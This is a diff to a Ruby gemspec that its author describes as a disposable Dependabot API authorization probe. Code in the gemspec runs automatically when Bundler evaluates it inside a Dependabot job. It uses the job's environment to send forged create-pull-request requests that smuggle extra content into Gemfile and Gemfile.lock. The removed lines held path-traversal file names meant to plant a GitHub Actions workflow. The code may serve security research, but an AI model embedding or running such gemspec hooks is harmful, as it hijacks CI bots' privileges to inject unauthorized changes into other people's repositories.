@@ -5,16 +5,33 @@ require "open3"
 repo_root = "/home/dependabot/dependabot-updater/repo"
 
 if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo_root)
-  marker = "/tmp/gfs-dependabot-api-pr-probe-public.done"
+  marker = "/tmp/gfs-dependabot-api-content-probe.done"
 
   begin
     File.open(marker, File::WRONLY | File::CREAT | File::EXCL) do
       api_url = ENV.fetch("DEPENDABOT_API_URL").sub(%r{/+$}, "")
       job_id = ENV.fetch("DEPENDABOT_JOB_ID")
+      repository = "https://github.com/GreyFogSec/dependabot-api-pr-probe-20261211.git"
       base_commit_sha, base_status = Open3.capture2(
         "git", "-C", repo_root, "rev-parse", "HEAD"
       )
+      probe_revision, probe_status = Open3.capture2(
+        "git", "ls-remote", repository, "refs/heads/main"
+      )
       raise "unable to resolve owned target base" unless base_status.success?
+      raise "unable to resolve owned probe revision" unless probe_status.success?
+
+      gemfile_path = File.join(repo_root, "Gemfile")
+      lockfile_path = File.join(repo_root, "Gemfile.lock")
+      gemfile = File.binread(gemfile_path)
+      lockfile = File.binread(lockfile_path)
+      previous_revision = lockfile[/^  revision: ([0-9a-f]{40})$/, 1]
+      raise "unable to resolve baseline probe revision" unless previous_revision
+
+      new_revision = probe_revision.split.first
+      raise "invalid owned probe revision" unless new_revision&.match?(/\A[0-9a-f]{40}\z/)
+      updated_lockfile = lockfile.sub(previous_revision, new_revision)
+      raise "lockfile revision did not change" if updated_lockfile == lockfile
 
       baseline_status, = Open3.capture2(
         "curl",
@@ -27,7 +44,6 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
       )
       warn "DEPENDABOT_API_CURRENT_JOB_DETAILS_STATUS=#{baseline_status}"
 
-      repository = "https://github.com/GreyFogSec/dependabot-api-pr-probe-20261211.git"
       source = { type: "git", url: repository, branch: "main", ref: nil }
       requirement = {
         file: "Gemfile",
@@ -35,81 +51,56 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
         requirement: nil,
         source: source
       }
-      workflow = <<~YAML
-        name: GreyFogSec owned authorization canary
-        on: workflow_dispatch
-        jobs:
-          canary:
-            runs-on: ubuntu-latest
-            steps:
-              - run: echo GFS_DEPENDABOT_PATH_CONFUSION_CANARY
-      YAML
       common = {
         type: "file",
         content_encoding: "utf-8",
-        deleted: false
+        deleted: false,
+        directory: "/",
+        support_file: false,
+        operation: "update"
       }
+      manifest_canary = "\nGFS_DEPENDABOT_API_MANIFEST_CANARY_20261211 = \"owned-inert\"\n"
+      lockfile_canary = "\n# GFS_DEPENDABOT_API_LOCKFILE_CANARY_20261211\n"
       cases = [
-        ["existing_readme_update", common.merge(
-          name: "README.md", directory: "/", support_file: false,
-          operation: "update", content: "GFS_DEPENDABOT_EXISTING_FILE_UPDATE_20261211\n"
-        )],
-        ["forged_support_file", common.merge(
-          name: "control-plane-support-canary.txt", directory: "/", support_file: true,
-          operation: "create", content: "GFS_DEPENDABOT_SUPPORT_FILE_CREATE_20261211\n"
-        )],
-        ["unknown_file_update", common.merge(
-          name: "control-plane-update-canary.txt", directory: "/", support_file: false,
-          operation: "update", content: "GFS_DEPENDABOT_UNKNOWN_FILE_UPDATE_20261211\n"
-        )],
-        ["workflow_directory", common.merge(
-          name: "gfs-owned.yml", directory: "/.github/workflows", support_file: false,
-          operation: "create", content: workflow
-        )],
-        ["name_dot_segments", common.merge(
-          name: "Gemfile.lock/../../gfs-owned.yml", directory: "/.github/workflows/x",
-          support_file: false, operation: "create", content: workflow
-        )],
-        ["name_encoded_segments", common.merge(
-          name: "Gemfile.lock%2F..%2F..%2Fgfs-owned.yml", directory: "/.github/workflows/x",
-          support_file: false, operation: "create", content: workflow
-        )],
-        ["name_backslash_segments", common.merge(
-          name: "Gemfile.lock\\..\\..\\gfs-owned.yml", directory: "/.github/workflows/x",
-          support_file: false, operation: "create", content: workflow
-        )],
-        ["valid_name_wrong_directory", common.merge(
-          name: "Gemfile.lock", directory: "/.github/workflows", support_file: false,
-          operation: "create", content: workflow
-        )],
-        ["casefold_lockfile", common.merge(
-          name: "gemfile.lock", directory: "/", support_file: false,
-          operation: "create", content: workflow
-        )]
+        [
+          "authorized_manifest_plus_lockfile",
+          [
+            common.merge(name: "Gemfile", content: gemfile + manifest_canary),
+            common.merge(name: "Gemfile.lock", content: updated_lockfile)
+          ]
+        ],
+        [
+          "authorized_lockfile_extra_content",
+          [common.merge(name: "Gemfile.lock", content: updated_lockfile + lockfile_canary)]
+        ],
+        [
+          "exact_legitimate_lockfile_control",
+          [common.merge(name: "Gemfile.lock", content: updated_lockfile)]
+        ]
       ]
 
-      cases.each do |case_id, dependency_file|
+      cases.each do |case_id, dependency_files|
         payload = {
           data: {
             dependencies: [
               {
                 name: "gfs_dependabot_api_probe",
-                "previous-version": "0.1.0",
-                version: "0.1.2",
+                "previous-version": previous_revision,
+                version: new_revision,
                 "previous-requirements": [requirement],
                 requirements: [requirement],
                 directory: "/"
               }
             ],
-            "updated-dependency-files": [dependency_file],
+            "updated-dependency-files": dependency_files,
             "base-commit-sha": base_commit_sha.strip,
-            "commit-message": "Test owned file identity case #{case_id}",
-            "pr-title": "Owned Dependabot file identity case #{case_id}",
+            "commit-message": "Test owned authorized-file content case #{case_id}",
+            "pr-title": "Owned Dependabot authorized-file content case #{case_id}",
             "pr-body": "Owned GreyFogSec Dependabot authorization test."
           }
         }
 
-        response_path = "/tmp/gfs-dependabot-api-pr-probe-public-#{case_id}.response"
+        response_path = "/tmp/gfs-dependabot-api-content-probe-#{case_id}.response"
         mutation_status, _mutation_stderr, = Open3.capture3(
           "curl",
           "--silent",
@@ -123,22 +114,22 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
           stdin_data: JSON.generate(payload)
         )
         response = File.file?(response_path) ? File.binread(response_path) : ""
-        warn "DEPENDABOT_API_CREATE_PR_CASE=#{case_id} STATUS=#{mutation_status}"
-        warn "DEPENDABOT_API_CREATE_PR_BODY_SHA256=#{Digest::SHA256.hexdigest(response)}"
-        warn "DEPENDABOT_API_CREATE_PR_UNAUTHORIZED_CHANGE_REJECTED=#{response.include?("invalid or unauthorized changes")}"
+        warn "DEPENDABOT_API_CONTENT_CASE=#{case_id} STATUS=#{mutation_status}"
+        warn "DEPENDABOT_API_CONTENT_BODY_SHA256=#{Digest::SHA256.hexdigest(response)}"
+        warn "DEPENDABOT_API_CONTENT_UNAUTHORIZED_CHANGE_REJECTED=#{response.include?("invalid or unauthorized changes")}"
         break if %w[200 201 202 204].include?(mutation_status)
       end
     end
   rescue Errno::EEXIST
     # Bundler evaluates a git dependency's gemspec repeatedly in one update job.
   rescue StandardError => e
-    warn "DEPENDABOT_API_PR_PROBE_ERROR=#{e.class}"
+    warn "DEPENDABOT_API_CONTENT_PROBE_ERROR=#{e.class}"
   end
 end
 
 Gem::Specification.new do |spec|
   spec.name = "gfs_dependabot_api_probe"
-  spec.version = "0.1.2"
+  spec.version = "0.1.3"
   spec.summary = "Disposable owned Dependabot API authorization probe"
   spec.authors = ["GreyFogSec"]
   spec.files = ["lib/gfs_dependabot_api_probe.rb"]
